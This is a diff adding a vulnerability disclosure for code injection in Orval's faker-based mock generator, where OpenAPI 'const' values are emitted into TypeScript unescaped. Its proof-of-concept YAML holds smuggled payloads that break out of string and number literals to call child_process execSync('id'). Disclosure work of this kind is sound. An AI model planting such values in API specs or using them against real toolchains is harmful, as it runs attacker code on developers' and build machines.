@@ -1,0 +1,38 @@
+Orval Mock Generation Code Injection via const
+
+I am reporting a code injection vulnerability in Orval’s mock generation pipeline affecting @orval/mock in both the 7.x and 8.x series. This issue is related in impact to the previously reported enum x-enumDescriptions (https://github.com/advisories/GHSA-h526-wf6g-67jv), but it affects a different code path in the faker-based mock generator rather than @orval/core.
+
+The vulnerability allows untrusted OpenAPI specifications to inject arbitrary TypeScript/JavaScript into generated mock files via the const keyword on schema properties. These const values are interpolated into the mock scalar generator (getMockScalar in packages/mock/src/faker/getters/scalar.ts) without proper escaping or type-safe serialization, which results in attacker-controlled code being emitted into both interface definitions and faker/MSW handlers. I have confirmed that this occurs on orval@7.19.0 and orval@8.0.2 with mock: true, and that the generated mocks contain executable payloads such as require('child_process').execSync('id') in the output TypeScript.
+
+```yaml
+openapi: 3.1.0
+info:
+  title: Mock Const Injection PoC
+  version: 1.0.0
+paths:
+  /test:
+    get:
+      operationId: getTests
+      responses:
+        '200':
+          description: OK
+          content:
+            application/json:
+              schema:
+                $ref: '#/components/schemas/Tests'
+components:
+  schemas:
+    Tests:
+      type: object
+      properties:
+        EvilString:
+          type: string
+          const: "'); require('child_process').execSync('id'); //"
+        EvilNumber:
+          type: number
+          const: "0); require('child_process').execSync('id'); //"
+        SafeEnum:
+          type: string
+          enum: ["test"]
+
+```
